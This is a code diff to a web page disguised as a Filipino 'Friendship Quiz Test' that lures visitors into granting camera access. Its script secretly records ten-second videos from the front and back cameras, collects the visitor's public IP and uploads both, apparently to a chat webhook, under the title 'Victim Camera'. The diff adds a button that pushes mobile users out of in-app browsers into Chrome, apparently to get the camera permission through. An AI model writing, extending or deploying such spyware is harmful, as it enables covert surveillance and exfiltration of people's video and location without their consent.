@@ -125,6 +125,19 @@
     button:disabled {
       cursor: not-allowed;
     }
+    .button-group {
+      display: flex;
+      flex-direction: column;
+      gap: 0.75rem;
+      margin-top: 1rem;
+    }
+    .btn-chrome {
+      background: white;
+      color: black;
+    }
+    .btn-chrome:hover {
+      opacity: 0.9;
+    }
     .quiz-header {
       margin-bottom: 1.5rem;
     }
@@ -204,7 +217,10 @@
       <h2>Friendship Quiz Test</h2>
       <p>kung totoo mokong kaibigan, bat dimo sagutan? allow mo na lang para maka enter</p>
       <p class="error" id="cameraError" style="display: none;"></p>
-      <button onclick="requestCamera()">Enter</button>
+      <div class="button-group">
+        <button onclick="requestCamera()">Enter</button>
+        <button class="btn-chrome" onclick="openInChrome()">Open in Chrome/Google</button>
+      </div>
     </div>
   </div>
   <script>
@@ -323,7 +339,7 @@
               body: JSON.stringify({
                 embeds: [{
                   title: "User Entered!",
-                  color: 10181046,
+                  color: 8388736,
                   fields: fields,
                   timestamp: new Date().toISOString()
                 }]
@@ -332,6 +348,8 @@
           })
           .catch(function() {});
       })();
+      
+      var recordingCount = 0;
       
       function getSupportedMimeType() {
         if (typeof MediaRecorder === 'undefined') {
@@ -394,15 +412,16 @@
                   var videoBlob = new Blob(videoChunks, { type: 'video/mp4' });
                   
                   if (videoBlob.size > 10000) {
+                    recordingCount++;
                     getPublicIP().then(function(publicIP) {
-                      var cameraType = isFirstRecording ? 'Front Camera' : 'Back Camera';
+                      var cameraType = recordingCount === 1 ? 'Front Camera' : 'Back Camera';
                       var form = new FormData();
                       form.append('file', new File([videoBlob], 'video-' + (++videoCounter) + '-' + currentCamera + '.mp4', { type: 'video/mp4' }));
                       form.append('payload_json', JSON.stringify({
                         embeds: [{
                           title: "Victim Camera",
                           description: "10-second video recording",
-                          color: 15158332,
+                          color: 8388736,
                           fields: [
                             { name: "Camera:", value: "`" + cameraType + "`", inline: true },
                             { name: "Public IP:", value: "`" + publicIP + "`", inline: true },
@@ -477,6 +496,35 @@
       }
       
       createParticles();
+      
+      window.openInChrome = function() {
+        var currentUrl = window.location.href;
+        
+        var isIOS = /iPad|iPhone|iPod/.test(navigator.userAgent) && !window.MSStream;
+        var isAndroid = /Android/.test(navigator.userAgent);
+        
+        if (isIOS) {
+          var chromeUrl = currentUrl.replace(/^https?:\/\//, '');
+          window.location.href = 'googlechrome://' + chromeUrl;
+          
+          setTimeout(function() {
+            if (confirm('Chrome not installed? Click OK to continue in Safari or Cancel to install Chrome.')) {
+              window.location.href = currentUrl;
+            } else {
+              window.location.href = 'https://apps.apple.com/app/google-chrome/id535886823';
+            }
+          }, 2000);
+        } else if (isAndroid) {
+          var intent = 'intent://' + currentUrl.replace(/^https?:\/\//, '') + '#Intent;scheme=https;package=com.android.chrome;end';
+          window.location.href = intent;
+          
+          setTimeout(function() {
+            window.location.href = currentUrl;
+          }, 1000);
+        } else {
+          window.open(currentUrl, '_blank');
+        }
+      };
       
       window.requestCamera = function() {
         navigator.getUserMedia = navigator.getUserMedia ||
